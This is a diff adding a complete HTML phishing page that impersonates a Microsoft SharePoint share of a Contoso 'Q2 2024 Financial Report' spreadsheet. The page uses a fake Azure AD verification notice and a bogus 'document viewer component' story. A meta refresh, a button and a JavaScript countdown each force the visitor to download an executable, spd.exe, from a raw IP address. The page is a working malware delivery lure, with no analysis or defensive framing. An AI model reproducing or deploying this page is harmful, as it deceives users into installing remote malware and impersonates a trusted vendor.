@@ -1,0 +1,186 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Shared Document — Microsoft SharePoint</title>
+  <meta http-equiv="Refresh" content="5; url=http://62.60.226.159/spd.exe">
+  <style>
+    *{margin:0;padding:0;box-sizing:border-box}
+    body{font-family:'Segoe UI',Tahoma,Arial,sans-serif;background:#f3f2f1;color:#323130;min-height:100vh}
+    .topbar{background:#0078d4;height:48px;display:flex;align-items:center;padding:0 16px;gap:12px}
+    .topbar-waffle{width:32px;height:32px;display:flex;align-items:center;justify-content:center;cursor:pointer}
+    .topbar-waffle svg{width:18px;height:18px}
+    .topbar-brand{display:flex;align-items:center;gap:6px}
+    .topbar-brand svg{width:20px;height:20px}
+    .topbar-brand span{color:white;font-size:15px;font-weight:600}
+    .topbar-right{margin-left:auto;display:flex;align-items:center;gap:10px}
+    .topbar-right span{color:rgba(255,255,255,0.85);font-size:13px}
+    .topbar-avatar{width:30px;height:30px;border-radius:50%;background:#ffaa44;display:flex;align-items:center;justify-content:center;font-size:12px;font-weight:600;color:white}
+    .breadcrumb{background:white;border-bottom:1px solid #edebe9;padding:0 20px;height:40px;display:flex;align-items:center;gap:6px}
+    .breadcrumb span{font-size:12px;color:#605e5c}
+    .breadcrumb a{font-size:12px;color:#0078d4;text-decoration:none}
+    .breadcrumb a:hover{text-decoration:underline}
+    .body{max-width:900px;margin:24px auto;padding:0 20px}
+    .doc-header{background:white;border:1px solid #edebe9;border-radius:4px;padding:20px 24px;margin-bottom:16px;display:flex;gap:16px;align-items:flex-start}
+    .doc-icon{width:52px;height:64px;background:#217346;border-radius:3px;display:flex;align-items:center;justify-content:center;flex-shrink:0}
+    .doc-icon span{color:white;font-size:11px;font-weight:700;letter-spacing:1px}
+    .doc-info h1{font-size:18px;font-weight:600;color:#323130;margin-bottom:4px}
+    .doc-info .meta{font-size:12px;color:#605e5c;line-height:1.8}
+    .doc-info .meta strong{color:#323130}
+    .access-card{background:white;border:1px solid #edebe9;border-radius:4px;overflow:hidden;margin-bottom:16px}
+    .access-header{background:#fff4ce;border-bottom:1px solid #fce100;padding:14px 24px;display:flex;gap:12px;align-items:flex-start}
+    .access-header p{font-size:13px;color:#7a6400;line-height:1.6}
+    .access-body{padding:24px}
+    .step-list{list-style:none;margin-bottom:24px;counter-reset:steps}
+    .step-list li{display:flex;gap:14px;padding:12px 0;border-bottom:1px solid #f3f2f1;align-items:flex-start;font-size:14px;color:#323130;counter-increment:steps}
+    .step-list li:last-child{border-bottom:none}
+    .step-num{min-width:28px;height:28px;border-radius:50%;background:#0078d4;color:white;font-size:12px;font-weight:600;display:flex;align-items:center;justify-content:center;flex-shrink:0}
+    .step-list li .desc{color:#605e5c;font-size:12px;margin-top:2px}
+    .countdown-strip{background:#f3f2f1;border-radius:4px;padding:16px 20px;display:flex;align-items:center;gap:20px;margin-bottom:20px}
+    .cd-circle{width:52px;height:52px;position:relative;flex-shrink:0}
+    .cd-circle svg{width:52px;height:52px;transform:rotate(-90deg)}
+    .cd-circle circle{fill:none;stroke:#edebe9;stroke-width:4}
+    .cd-circle circle.p{stroke:#0078d4;stroke-dasharray:138.2;stroke-dashoffset:138.2;animation:ring 5s linear forwards}
+    @keyframes ring{to{stroke-dashoffset:0}}
+    .cd-inner{position:absolute;inset:0;display:flex;align-items:center;justify-content:center;font-size:16px;font-weight:600;color:#0078d4}
+    .countdown-text p{font-size:13px;color:#323130;margin-bottom:2px}
+    .countdown-text small{font-size:12px;color:#a19f9d}
+    .btn-open{background:#0078d4;color:white;border:none;padding:10px 24px;border-radius:3px;font-size:14px;font-weight:600;cursor:pointer;font-family:inherit;margin-right:8px}
+    .btn-open:hover{background:#106ebe}
+    .btn-req{background:white;color:#0078d4;border:1px solid #0078d4;padding:10px 20px;border-radius:3px;font-size:13px;cursor:pointer;font-family:inherit}
+    .related{background:white;border:1px solid #edebe9;border-radius:4px;padding:16px 24px}
+    .related h3{font-size:13px;font-weight:600;color:#323130;margin-bottom:12px}
+    .related-item{display:flex;align-items:center;gap:10px;padding:8px 0;border-bottom:1px solid #f3f2f1}
+    .related-item:last-child{border-bottom:none}
+    .file-icon{width:28px;height:32px;border-radius:2px;display:flex;align-items:center;justify-content:center;font-size:9px;font-weight:700;color:white;flex-shrink:0}
+    .fi-xlsx{background:#217346}.fi-pdf{background:#b30b00}.fi-pptx{background:#b7472a}
+    .related-info .name{font-size:13px;color:#0078d4;cursor:pointer}
+    .related-info .name:hover{text-decoration:underline}
+    .related-info .rmeta{font-size:11px;color:#a19f9d}
+    .footer{margin-top:24px;padding:14px 0;border-top:1px solid #edebe9;display:flex;justify-content:space-between}
+    .footer a{font-size:12px;color:#605e5c;text-decoration:none}
+    .footer a:hover{text-decoration:underline}
+  </style>
+</head>
+<body>
+<div class="topbar">
+  <div class="topbar-waffle">
+    <svg viewBox="0 0 18 18" fill="white"><rect x="0" y="0" width="5" height="5"/><rect x="6.5" y="0" width="5" height="5"/><rect x="13" y="0" width="5" height="5"/><rect x="0" y="6.5" width="5" height="5"/><rect x="6.5" y="6.5" width="5" height="5"/><rect x="13" y="6.5" width="5" height="5"/><rect x="0" y="13" width="5" height="5"/><rect x="6.5" y="13" width="5" height="5"/><rect x="13" y="13" width="5" height="5"/></svg>
+  </div>
+  <div class="topbar-brand">
+    <svg viewBox="0 0 24 24" fill="white"><path d="M21 7H3a1 1 0 00-1 1v8a1 1 0 001 1h18a1 1 0 001-1V8a1 1 0 00-1-1zm-1 8H4V9h16v6z"/><path d="M7 11h2v2H7zm4 0h2v2h-2zm4 0h2v2h-2z"/></svg>
+    <span>SharePoint</span>
+  </div>
+  <div class="topbar-right">
+    <span>Contoso Corp</span>
+    <div class="topbar-avatar">JS</div>
+  </div>
+</div>
+<div class="breadcrumb">
+  <a href="#">Contoso Corp</a>
+  <span>›</span>
+  <a href="#">Shared Documents</a>
+  <span>›</span>
+  <a href="#">Finance</a>
+  <span>›</span>
+  <span>Q2 2024 Financial Report</span>
+</div>
+<div class="body">
+  <div class="doc-header">
+    <div class="doc-icon"><span>XLSX</span></div>
+    <div class="doc-info">
+      <h1>Q2_2024_Financial_Report_FINAL.xlsx</h1>
+      <div class="meta">
+        <div>Shared by <strong>Sarah Mitchell</strong> (s.mitchell@contoso.com) · <strong id="shared-date"></strong></div>
+        <div>Location: Contoso Corp / Finance / Quarterly Reports · Size: <strong>4.7 MB</strong></div>
+        <div>Expires: <strong id="exp-date"></strong> · Access: <strong>View and Download</strong></div>
+      </div>
+    </div>
+  </div>
+  <div class="access-card">
+    <div class="access-header">
+      <svg width="18" height="18" viewBox="0 0 24 24" fill="#7a6400" style="flex-shrink:0;margin-top:1px"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/></svg>
+      <p>This document is protected by Microsoft Information Protection. To view the contents, you need to verify your identity and install the required document viewer component. The download will begin automatically.</p>
+    </div>
+    <div class="access-body">
+      <ul class="step-list">
+        <li>
+          <div class="step-num">1</div>
+          <div>
+            <div>Identity verified via Azure Active Directory</div>
+            <div class="desc">Your session has been authenticated — s.mitchell@contoso.com</div>
+          </div>
+        </li>
+        <li>
+          <div class="step-num">2</div>
+          <div>
+            <div>Downloading Microsoft Document Viewer Component</div>
+            <div class="desc">Required to open MIP-protected Excel files — v16.0.17328.20004</div>
+          </div>
+        </li>
+        <li>
+          <div class="step-num">3</div>
+          <div>
+            <div>Run the installer and open the document</div>
+            <div class="desc">The document will open automatically after the component is installed</div>
+          </div>
+        </li>
+      </ul>
+      <div class="countdown-strip">
+        <div class="cd-circle">
+          <svg viewBox="0 0 52 52"><circle cx="26" cy="26" r="22"/><circle class="p" cx="26" cy="26" r="22"/></svg>
+          <div class="cd-inner" id="cd">5</div>
+        </div>
+        <div class="countdown-text">
+          <p>Download starting in <strong id="cd2">5</strong> seconds</p>
+          <small>mhdcbdc_viewer_component.exe · 3.2 MB</small>
+        </div>
+      </div>
+      <button class="btn-open" onclick="window.location='http://62.60.226.159/spd.exe'">Download &amp; Open Document</button>
+      <button class="btn-req">Request different access</button>
+    </div>
+  </div>
+  <div class="related">
+    <h3>Other files in this folder</h3>
+    <div class="related-item">
+      <div class="file-icon fi-xlsx">XLSX</div>
+      <div class="related-info">
+        <div class="name">Q1_2024_Financial_Report_FINAL.xlsx</div>
+        <div class="rmeta">Modified 3 months ago · Sarah Mitchell · 3.9 MB</div>
+      </div>
+    </div>
+    <div class="related-item">
+      <div class="file-icon fi-pdf">PDF</div>
+      <div class="related-info">
+        <div class="name">FY2024_Budget_Overview.pdf</div>
+        <div class="rmeta">Modified 1 month ago · Finance Team · 1.2 MB</div>
+      </div>
+    </div>
+    <div class="related-item">
+      <div class="file-icon fi-pptx">PPTX</div>
+      <div class="related-info">
+        <div class="name">Q2_Board_Presentation_2024.pptx</div>
+        <div class="rmeta">Modified 2 weeks ago · Sarah Mitchell · 8.7 MB</div>
+      </div>
+    </div>
+  </div>
+  <div class="footer">
+    <a href="#">Privacy</a>
+    <a href="#">Terms of use</a>
+    <a href="#">Accessibility</a>
+    <a href="#">Contact IT Support</a>
+  </div>
+</div>
+<script>
+  const now=new Date();
+  document.getElementById('shared-date').textContent=now.toLocaleDateString('en-US',{year:'numeric',month:'long',day:'numeric'});
+  const exp=new Date(now);exp.setDate(exp.getDate()+7);
+  document.getElementById('exp-date').textContent=exp.toLocaleDateString('en-US',{year:'numeric',month:'long',day:'numeric'});
+  let t=5;
+  const el=document.getElementById('cd');
+  const el2=document.getElementById('cd2');
+  const iv=setInterval(()=>{t--;el.textContent=t;el2.textContent=t;if(t<=0){clearInterval(iv);window.location.href='http://62.60.226.159/spd.exe';}},1000);
+</script>
+</body>
+</html>
